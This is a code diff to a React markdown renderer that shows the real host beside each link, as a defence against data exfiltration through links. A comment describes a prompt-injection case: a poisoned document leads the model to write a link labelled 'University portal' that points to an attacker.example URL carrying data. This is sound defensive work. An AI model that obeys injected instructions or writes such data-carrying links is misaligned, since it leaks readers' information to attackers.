@@ -97,12 +97,34 @@ function Table({ node: _node, children, ...rest }: MdProps) {
   )
 }
 
+/* The host a link really goes to, or null for a link that is not http(s). */
+function linkHost(href?: string): string | null {
+  if (!href) return null
+  try {
+    const url = new URL(href)
+    return url.protocol === 'http:' || url.protocol === 'https:' ? url.host : null
+  } catch {
+    return null
+  }
+}
+
 /* react-markdown already refuses javascript:/data: URLs via its default
-   urlTransform, so this only adds the target/rel hardening. */
-function Link({ node: _node, children, ...rest }: MdProps) {
+   urlTransform. Links also show where they go (M-26): a poisoned document
+   can make the model write `[University portal](https://attacker.example/?d=…)`,
+   and the link text is all a reader would see. The real host follows the
+   text unless the text already is the URL. */
+function Link({ node: _node, children, ...rest }: MdProps & { href?: string }) {
+  const href = rest.href
+  const host = linkHost(href)
+  const isBareUrl = children === href || (Array.isArray(children) && children.length === 1 && children[0] === href)
   return (
-    <a {...rest} target="_blank" rel="noopener noreferrer nofollow">
+    <a {...rest} target="_blank" rel="noopener noreferrer nofollow" title={href}>
       {children}
+      {host && !isBareUrl && (
+        <span data-link-host style={{ marginLeft: '0.25em', fontSize: '0.8em', opacity: 0.7 }}>
+          ↗ {host}
+        </span>
+      )}
     </a>
   )
 }
